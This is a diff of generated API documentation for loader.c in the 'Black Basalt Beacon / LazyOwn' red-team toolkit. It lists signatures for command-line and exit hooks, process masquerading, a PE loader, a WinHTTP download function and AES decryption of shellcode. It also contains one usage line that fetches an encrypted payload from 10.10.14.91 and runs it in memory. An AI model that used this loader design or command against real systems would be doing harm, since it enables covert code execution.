@@ -1,12 +1,12 @@
 # `loader.c`
 
-> Source: [loader.c:1](../../loader.c#L1) | language `c` | coverage 19.6% | [API index](../index.md)
+> Source: [loader.c:1](../../loader.c#L1) | language `c` | coverage 20.0% | [API index](../index.md)
 
 ## Contents
 
 - **Structs:** [`DATA`](#data), [`_BASE_RELOCATION_ENTRY`](#_base_relocation_entry), [`_MODULEINFO`](#_moduleinfo)
 - **Type Aliases:** [`12`](#12), [`NTSTATUS`](#ntstatus), [`lpBaseOfDll`](#lpbaseofdll), [`HCRYPTPROV`](#hcryptprov), [`HCRYPTHASH`](#hcrypthash), [`HCRYPTKEY`](#hcryptkey), [`HINTERNET`](#hinternet), [`ALG_ID`](#alg_id), [`INTERNET_PORT`](#internet_port)
-- **Functions:** [`hookGetCommandLineW`](#hookgetcommandlinew), [`hookGetCommandLineA`](#hookgetcommandlinea), [`hook__p___argv`](#hook__p___argv), [`hook__p___wargv`](#hook__p___wargv), [`hook__p___argc`](#hook__p___argc), [`hook__wgetmainargs`](#hook__wgetmainargs), [`hook__getmainargs`](#hook__getmainargs), [`hookexit`](#hookexit), [`hookExitProcess`](#hookexitprocess), [`masqueradeCmdline`](#masqueradecmdline), [`GetNTHeaders`](#getntheaders), [`GetPEDirectory`](#getpedirectory), [`RepairIAT`](#repairiat), [`my_stricmp`](#my_stricmp), [`RunPE`](#runpe), [`PELoader`](#peloader), [`GetData`](#getdata), [`DecryptAES`](#decryptaes), [`go`](#go)
+- **Functions:** [`hookGetCommandLineW`](#hookgetcommandlinew), [`hookGetCommandLineA`](#hookgetcommandlinea), [`hook__p___argv`](#hook__p___argv), [`hook__p___wargv`](#hook__p___wargv), [`hook__p___argc`](#hook__p___argc), [`hook__wgetmainargs`](#hook__wgetmainargs), [`hook__getmainargs`](#hook__getmainargs), [`hookexit`](#hookexit), [`hookExitProcess`](#hookexitprocess), [`masqueradeCmdline`](#masqueradecmdline), [`GetNTHeaders`](#getntheaders), [`GetPEDirectory`](#getpedirectory), [`RepairIAT`](#repairiat), [`my_stricmp`](#my_stricmp), [`PELoader`](#peloader), [`GetData`](#getdata), [`DecryptAES`](#decryptaes), [`go`](#go)
 - **Macros:** [`WIN32_LEAN_AND_MEAN`](#win32_lean_and_mean), [`NT_SUCCESS`](#nt_success), [`NtCurrentProcess`](#ntcurrentprocess), [`PROV_RSA_AES`](#prov_rsa_aes), [`CRYPT_VERIFYCONTEXT`](#crypt_verifycontext), [`CALG_SHA_256`](#calg_sha_256), [`CALG_AES_256`](#calg_aes_256), [`WINHTTP_ACCESS_TYPE_DEFAULT_PROXY`](#winhttp_access_type_default_proxy), [`WINHTTP_NO_PROXY_NAME`](#winhttp_no_proxy_name), [`WINHTTP_NO_PROXY_BYPASS`](#winhttp_no_proxy_bypass), [`WINHTTP_NO_REFERER`](#winhttp_no_referer), [`WINHTTP_DEFAULT_ACCEPT_TYPES`](#winhttp_default_accept_types), [`WINHTTP_NO_ADDITIONAL_HEADERS`](#winhttp_no_additional_headers), [`WINHTTP_NO_REQUEST_DATA`](#winhttp_no_request_data)
 - **Variables:** [`__imp_LoadLibraryA`](#__imp_loadlibrarya), [`__imp_GetProcAddress`](#__imp_getprocaddress)
 
@@ -52,7 +52,7 @@ flowchart LR
     n_loader_c__GetPEDirectory(["GetPEDirectory"])
     n_loader_c__GetNTHeaders(["GetNTHeaders"])
     n_loader_c__RepairIAT(["RepairIAT"])
-    n_loader_c__my_stricmp_383(["my_stricmp"])
+    n_loader_c__my_stricmp_524(["my_stricmp"])
     n_loader_c__PELoader(["PELoader"])
     n_loader_c__NTSTATUS(["NTSTATUS"])
     n_loader_c__NtCurrentProcess(["NtCurrentProcess"])
@@ -64,12 +64,11 @@ flowchart LR
     n_loader_fluc_c__BOOL["loader_fluc.BOOL"]
     n_loader_fluc_c__LPVOID["loader_fluc.LPVOID"]
     n_desktop_vnc_c__BeaconPrintf["desktop_vnc.BeaconPrintf"]
-    n_loader_fluc_c__DWORD["loader_fluc.DWORD"]
     n_loader_fluc_c__HANDLE["loader_fluc.HANDLE"]
     n_loader_c__hookExitProcess --> n_loader_c__hookexit
     n_loader_c__GetPEDirectory --> n_loader_c__GetNTHeaders
     n_loader_c__RepairIAT --> n_loader_c__GetPEDirectory
-    n_loader_c__RepairIAT --> n_loader_c__my_stricmp_383
+    n_loader_c__RepairIAT --> n_loader_c__my_stricmp_524
     n_loader_c__PELoader --> n_loader_c__GetNTHeaders
     n_loader_c__PELoader --> n_loader_c__GetPEDirectory
     n_loader_c__PELoader --> n_loader_c__NTSTATUS
@@ -84,12 +83,12 @@ flowchart LR
     n_loader_c__masqueradeCmdline -.-> n_loader_fluc_c__LPVOID
     n_loader_c__PELoader -.-> n_desktop_vnc_c__BeaconPrintf
     n_loader_c__PELoader -.-> n_loader_fluc_c__BOOL
-    n_loader_c__PELoader -.-> n_loader_fluc_c__DWORD
     n_loader_c__PELoader -.-> n_loader_fluc_c__HANDLE
     n_loader_c__PELoader -.-> n_loader_fluc_c__LPVOID
     n_loader_c__GetData -.-> n_desktop_vnc_c__BeaconPrintf
     n_loader_c__GetData -.-> n_loader_fluc_c__BOOL
     n_loader_c__GetData -.-> n_loader_fluc_c__LPVOID
+    n_loader_c__DecryptAES -.-> n_desktop_vnc_c__BeaconPrintf
 ```
 
 ## Structs
@@ -98,7 +97,7 @@ flowchart LR
 
 ### `DATA`
 
-`struct` | [loader.c:35](../../loader.c#L35)
+`struct` | [loader.c:27](../../loader.c#L27)
 
 ```c
 typedef struct
@@ -112,7 +111,7 @@ TIPOS MANUALES
 
 ### `_BASE_RELOCATION_ENTRY`
 
-`struct` | [loader.c:40](../../loader.c#L40)
+`struct` | [loader.c:32](../../loader.c#L32)
 
 ```c
 typedef struct _BASE_RELOCATION_ENTRY
@@ -124,7 +123,7 @@ typedef struct _BASE_RELOCATION_ENTRY
 
 ### `_MODULEINFO`
 
-`struct` | [loader.c:52](../../loader.c#L52)
+`struct` | [loader.c:44](../../loader.c#L44)
 
 ```c
 typedef struct _MODULEINFO
@@ -138,7 +137,7 @@ typedef struct _MODULEINFO
 
 ### `12`
 
-`type_alias` | [loader.c:39](../../loader.c#L39)
+`type_alias` | [loader.c:31](../../loader.c#L31)
 
 ```c
 typedef struct _BASE_RELOCATION_ENTRY { WORD Offset : 12;
@@ -150,7 +149,7 @@ typedef struct _BASE_RELOCATION_ENTRY { WORD Offset : 12;
 
 ### `NTSTATUS`
 
-`type_alias` | [loader.c:44](../../loader.c#L44)
+`type_alias` | [loader.c:36](../../loader.c#L36)
 
 ```c
 typedef LONG NTSTATUS;
@@ -162,7 +161,7 @@ typedef LONG NTSTATUS;
 
 ### `lpBaseOfDll`
 
-`type_alias` | [loader.c:51](../../loader.c#L51)
+`type_alias` | [loader.c:43](../../loader.c#L43)
 
 ```c
 typedef struct _MODULEINFO { LPVOID lpBaseOfDll;
@@ -176,7 +175,7 @@ define NtCurrentProcess() ((HANDLE)(LONG_PTR)-1)
 
 ### `HCRYPTPROV`
 
-`type_alias` | [loader.c:57](../../loader.c#L57)
+`type_alias` | [loader.c:49](../../loader.c#L49)
 
 ```c
 typedef ULONG_PTR HCRYPTPROV;
@@ -188,7 +187,7 @@ typedef ULONG_PTR HCRYPTPROV;
 
 ### `HCRYPTHASH`
 
-`type_alias` | [loader.c:59](../../loader.c#L59)
+`type_alias` | [loader.c:51](../../loader.c#L51)
 
 ```c
 typedef ULONG_PTR HCRYPTHASH;
@@ -200,7 +199,7 @@ typedef ULONG_PTR HCRYPTHASH;
 
 ### `HCRYPTKEY`
 
-`type_alias` | [loader.c:60](../../loader.c#L60)
+`type_alias` | [loader.c:52](../../loader.c#L52)
 
 ```c
 typedef ULONG_PTR HCRYPTKEY;
@@ -212,7 +211,7 @@ typedef ULONG_PTR HCRYPTKEY;
 
 ### `HINTERNET`
 
-`type_alias` | [loader.c:61](../../loader.c#L61)
+`type_alias` | [loader.c:53](../../loader.c#L53)
 
 ```c
 typedef void* HINTERNET;
@@ -224,7 +223,7 @@ typedef void* HINTERNET;
 
 ### `ALG_ID`
 
-`type_alias` | [loader.c:62](../../loader.c#L62)
+`type_alias` | [loader.c:54](../../loader.c#L54)
 
 ```c
 typedef WORD ALG_ID;
@@ -236,7 +235,7 @@ typedef WORD ALG_ID;
 
 ### `INTERNET_PORT`
 
-`type_alias` | [loader.c:63](../../loader.c#L63)
+`type_alias` | [loader.c:55](../../loader.c#L55)
 
 ```c
 typedef WORD INTERNET_PORT;
@@ -250,7 +249,7 @@ typedef WORD INTERNET_PORT;
 
 ### `hookGetCommandLineW`
 
-`function` | [loader.c:171](../../loader.c#L171)
+`function` | [loader.c:312](../../loader.c#L312)
 
 ```c
 LPWSTR hookGetCommandLineW()
@@ -266,7 +265,7 @@ HOOKS
 
 ### `hookGetCommandLineA`
 
-`function` | [loader.c:172](../../loader.c#L172)
+`function` | [loader.c:313](../../loader.c#L313)
 
 ```c
 LPSTR hookGetCommandLineA()
@@ -280,7 +279,7 @@ LPSTR hookGetCommandLineA()
 
 ### `hook__p___argv`
 
-`function` | [loader.c:173](../../loader.c#L173)
+`function` | [loader.c:314](../../loader.c#L314)
 
 ```c
 char*** __cdecl hook__p___argv(void)
@@ -294,7 +293,7 @@ char*** __cdecl hook__p___argv(void)
 
 ### `hook__p___wargv`
 
-`function` | [loader.c:174](../../loader.c#L174)
+`function` | [loader.c:315](../../loader.c#L315)
 
 ```c
 wchar_t*** __cdecl hook__p___wargv(void)
@@ -308,7 +307,7 @@ wchar_t*** __cdecl hook__p___wargv(void)
 
 ### `hook__p___argc`
 
-`function` | [loader.c:175](../../loader.c#L175)
+`function` | [loader.c:316](../../loader.c#L316)
 
 ```c
 int* __cdecl hook__p___argc(void)
@@ -322,7 +321,7 @@ int* __cdecl hook__p___argc(void)
 
 ### `hook__wgetmainargs`
 
-`function` | [loader.c:177](../../loader.c#L177)
+`function` | [loader.c:318](../../loader.c#L318)
 
 ```c
 int hook__wgetmainargs(int* _Argc, wchar_t*** _Argv, wchar_t*** _Env, int _useless_, void* _useless)
@@ -346,7 +345,7 @@ int hook__wgetmainargs(int* _Argc, wchar_t*** _Argv, wchar_t*** _Env, int _usele
 
 ### `hook__getmainargs`
 
-`function` | [loader.c:183](../../loader.c#L183)
+`function` | [loader.c:324](../../loader.c#L324)
 
 ```c
 int hook__getmainargs(int* _Argc, char*** _Argv, char*** _Env, int _useless_, void* _useless)
@@ -370,7 +369,7 @@ int hook__getmainargs(int* _Argc, char*** _Argv, char*** _Env, int _useless_, vo
 
 ### `hookexit`
 
-`function` | [loader.c:189](../../loader.c#L189)
+`function` | [loader.c:330](../../loader.c#L330)
 
 ```c
 int __cdecl hookexit(int status)
@@ -392,7 +391,7 @@ int __cdecl hookexit(int status)
 
 ### `hookExitProcess`
 
-`function` | [loader.c:200](../../loader.c#L200)
+`function` | [loader.c:341](../../loader.c#L341)
 
 ```c
 void __stdcall hookExitProcess(UINT statuscode)
@@ -414,7 +413,7 @@ void __stdcall hookExitProcess(UINT statuscode)
 
 ### `masqueradeCmdline`
 
-`function` | [loader.c:207](../../loader.c#L207)
+`function` | [loader.c:348](../../loader.c#L348)
 
 ```c
 void masqueradeCmdline()
@@ -432,7 +431,7 @@ MASCARADA
 
 ### `GetNTHeaders`
 
-`function` | [loader.c:304](../../loader.c#L304)
+`function` | [loader.c:445](../../loader.c#L445)
 
 ```c
 char* GetNTHeaders(char* pe_buffer)
@@ -456,7 +455,7 @@ PE UTILS (SIN CAMBIOS NECESARIOS)
 
 ### `GetPEDirectory`
 
-`function` | [loader.c:316](../../loader.c#L316)
+`function` | [loader.c:457](../../loader.c#L457)
 
 ```c
 IMAGE_DATA_DIRECTORY* GetPEDirectory(PVOID pe_buffer, size_t dir_id)
@@ -481,7 +480,7 @@ IMAGE_DATA_DIRECTORY* GetPEDirectory(PVOID pe_buffer, size_t dir_id)
 
 ### `RepairIAT`
 
-`function` | [loader.c:326](../../loader.c#L326)
+`function` | [loader.c:467](../../loader.c#L467)
 
 ```c
 BOOL RepairIAT(PVOID modulePtr)
@@ -505,7 +504,7 @@ BOOL RepairIAT(PVOID modulePtr)
 
 ### `my_stricmp`
 
-`function` | [loader.c:383](../../loader.c#L383)
+`function` | [loader.c:524](../../loader.c#L524)
 
 ```c
 my_stricmp(func_name, "exit") == 0 || my_stricmp(func_name, "_Exit") == 0 || ...
@@ -517,27 +516,7 @@ my_stricmp(func_name, "exit") == 0 || my_stricmp(func_name, "_Exit") == 0 || ...
 |---|---|---|---|
 | `exit` |  |  |  |
 
-*Called by:* [`go`](getsystem.c.md#go), [`RepairIAT`](#repairiat), [`PELoader`](loader_fluc.c.md#peloader), [`go`](sudo.c.md#go), [`go`](sudo.c.md#go)
-
----
-
-<a id="runpe"></a>
-
-### `RunPE`
-
-`function` | [loader.c:404](../../loader.c#L404)
-
-```c
-DWORD WINAPI RunPE(LPVOID lpParameter)
-```
-
-**Parameters**
-
-| Name | Type | Default | Description |
-|---|---|---|---|
-| `lpParameter` | `LPVOID` |  |  |
-
-**Returns:** `DWORD WINAPI`
+*Called by:* [`go`](getsystem.c.md#go), [`RepairIAT`](#repairiat), [`go`](sudo.c.md#go)
 
 ---
 
@@ -545,7 +524,7 @@ DWORD WINAPI RunPE(LPVOID lpParameter)
 
 ### `PELoader`
 
-`function` | [loader.c:410](../../loader.c#L410)
+`function` | [loader.c:592](../../loader.c#L592)
 
 ```c
 void PELoader(char* data, DWORD datasize)
@@ -558,7 +537,7 @@ void PELoader(char* data, DWORD datasize)
 | `data` | `char*` |  |  |
 | `datasize` | `DWORD` |  |  |
 
-*Calls:* [`BeaconPrintf`](desktop_vnc.c.md#beaconprintf), [`GetNTHeaders`](#getntheaders), [`GetPEDirectory`](#getpedirectory), [`NTSTATUS`](#ntstatus), [`NtCurrentProcess`](#ntcurrentprocess), [`RepairIAT`](#repairiat), [`masqueradeCmdline`](#masqueradecmdline), [`BOOL`](loader_fluc.c.md#bool), [`DWORD`](loader_fluc.c.md#dword), [`HANDLE`](loader_fluc.c.md#handle), [`LPVOID`](loader_fluc.c.md#lpvoid)
+*Calls:* [`BeaconPrintf`](desktop_vnc.c.md#beaconprintf), [`GetNTHeaders`](#getntheaders), [`GetPEDirectory`](#getpedirectory), [`NTSTATUS`](#ntstatus), [`NtCurrentProcess`](#ntcurrentprocess), [`RepairIAT`](#repairiat), [`masqueradeCmdline`](#masqueradecmdline), [`BOOL`](loader_fluc.c.md#bool), [`HANDLE`](loader_fluc.c.md#handle), [`LPVOID`](loader_fluc.c.md#lpvoid)
 
 *Called by:* [`go`](#go)
 
@@ -568,7 +547,7 @@ void PELoader(char* data, DWORD datasize)
 
 ### `GetData`
 
-`function` | [loader.c:508](../../loader.c#L508)
+`function` | [loader.c:761](../../loader.c#L761)
 
 ```c
 DATA GetData(wchar_t* whost, DWORD port, wchar_t* wresource, LPVOID (WINAPI *pVirtualAlloc_fn)(LPVOID, SIZE_T, DWORD, DWORD), BOOL (WINAPI *pVirtualFree_fn)(LPVOID, SIZE_T, DWORD))
@@ -598,7 +577,7 @@ DESCARGA
 
 ### `DecryptAES`
 
-`function` | [loader.c:701](../../loader.c#L701)
+`function` | [loader.c:954](../../loader.c#L954)
 
 ```c
 void DecryptAES(char* shellcode, DWORD shellcodeLen, char* key, DWORD keyLen)
@@ -625,7 +604,7 @@ AES DECRYPT
 
 ### `go`
 
-`function` | [loader.c:770](../../loader.c#L770)
+`function` | [loader.c:1023](../../loader.c#L1023)
 
 ```c
 void go(char *args, int alen)
@@ -650,29 +629,22 @@ FUNCIÓN PRINCIPAL BOF
 
 ### `WIN32_LEAN_AND_MEAN`
 
-`macro` | [loader.c:20](../../loader.c#L20)
+`macro` | [loader.c:12](../../loader.c#L12)
 
 ```c
 #define WIN32_LEAN_AND_MEAN
 ```
 
-This file is part of Black Basalt Beacon.
+This file is part of Black Basalt Beacon / LazyOwn.
 
-Black Basalt Beacon Object file prot is not free software:
-you can't redistribute it and/or modify
-it under the terms of our private License as published by
-the LazyOwn RedTeam, either version 1 of the License, or
-(at your option) any later version.
-
-Black Basalt Beacon BOF LazyLoader is distributed in the hope that it will be useful,
-but WITHOUT ANY WARRANTY; without even the implied warranty of
-MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-License for more details.
-
-You should have received a copy of the icense
-along with Black Basalt Beacon BOF LazyLoader.  If not, see <https://lazyown.ct.ws/>.
+SPDX-License-Identifier: LicenseRef-AGPL-NOAI-1.0
 
 Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
+
+Licensed under the AGPLv3 plus the NOAI terms of the
+AGPLv3 + NO ANTHROPIC + NO OPENAI + NO GOOGLE + NO XAI
+License (AGPL-NOAI-1.0). See the LICENSE file in this
+repository for the complete terms.
 
 ---
 
@@ -680,7 +652,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `NT_SUCCESS`
 
-`macro` | [loader.c:47](../../loader.c#L47)
+`macro` | [loader.c:39](../../loader.c#L39)
 
 ```c
 #define NT_SUCCESS(Status)
@@ -692,7 +664,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `NtCurrentProcess`
 
-`macro` | [loader.c:50](../../loader.c#L50)
+`macro` | [loader.c:42](../../loader.c#L42)
 
 ```c
 #define NtCurrentProcess()
@@ -706,7 +678,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `PROV_RSA_AES`
 
-`macro` | [loader.c:65](../../loader.c#L65)
+`macro` | [loader.c:57](../../loader.c#L57)
 
 ```c
 #define PROV_RSA_AES
@@ -718,7 +690,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `CRYPT_VERIFYCONTEXT`
 
-`macro` | [loader.c:66](../../loader.c#L66)
+`macro` | [loader.c:58](../../loader.c#L58)
 
 ```c
 #define CRYPT_VERIFYCONTEXT
@@ -730,7 +702,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `CALG_SHA_256`
 
-`macro` | [loader.c:67](../../loader.c#L67)
+`macro` | [loader.c:59](../../loader.c#L59)
 
 ```c
 #define CALG_SHA_256
@@ -742,7 +714,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `CALG_AES_256`
 
-`macro` | [loader.c:68](../../loader.c#L68)
+`macro` | [loader.c:60](../../loader.c#L60)
 
 ```c
 #define CALG_AES_256
@@ -754,7 +726,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `WINHTTP_ACCESS_TYPE_DEFAULT_PROXY`
 
-`macro` | [loader.c:70](../../loader.c#L70)
+`macro` | [loader.c:62](../../loader.c#L62)
 
 ```c
 #define WINHTTP_ACCESS_TYPE_DEFAULT_PROXY
@@ -766,7 +738,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `WINHTTP_NO_PROXY_NAME`
 
-`macro` | [loader.c:71](../../loader.c#L71)
+`macro` | [loader.c:63](../../loader.c#L63)
 
 ```c
 #define WINHTTP_NO_PROXY_NAME
@@ -778,7 +750,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `WINHTTP_NO_PROXY_BYPASS`
 
-`macro` | [loader.c:72](../../loader.c#L72)
+`macro` | [loader.c:64](../../loader.c#L64)
 
 ```c
 #define WINHTTP_NO_PROXY_BYPASS
@@ -790,7 +762,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `WINHTTP_NO_REFERER`
 
-`macro` | [loader.c:73](../../loader.c#L73)
+`macro` | [loader.c:65](../../loader.c#L65)
 
 ```c
 #define WINHTTP_NO_REFERER
@@ -802,7 +774,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `WINHTTP_DEFAULT_ACCEPT_TYPES`
 
-`macro` | [loader.c:74](../../loader.c#L74)
+`macro` | [loader.c:66](../../loader.c#L66)
 
 ```c
 #define WINHTTP_DEFAULT_ACCEPT_TYPES
@@ -814,7 +786,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `WINHTTP_NO_ADDITIONAL_HEADERS`
 
-`macro` | [loader.c:75](../../loader.c#L75)
+`macro` | [loader.c:67](../../loader.c#L67)
 
 ```c
 #define WINHTTP_NO_ADDITIONAL_HEADERS
@@ -826,7 +798,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `WINHTTP_NO_REQUEST_DATA`
 
-`macro` | [loader.c:76](../../loader.c#L76)
+`macro` | [loader.c:68](../../loader.c#L68)
 
 ```c
 #define WINHTTP_NO_REQUEST_DATA
@@ -840,7 +812,7 @@ Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
 
 ### `__imp_LoadLibraryA`
 
-`variable` `extern` | [loader.c:29](../../loader.c#L29)
+`variable` `extern` | [loader.c:21](../../loader.c#L21)
 
 ```c
 extern PVOID __imp_LoadLibraryA;
@@ -854,7 +826,7 @@ Ejemplo de uso: bof:http://10.10.14.91/loader.x64.o 10.10.14.91:80 cipher.bin ke
 
 ### `__imp_GetProcAddress`
 
-`variable` `extern` | [loader.c:30](../../loader.c#L30)
+`variable` `extern` | [loader.c:22](../../loader.c#L22)
 
 ```c
 extern PVOID __imp_GetProcAddress;
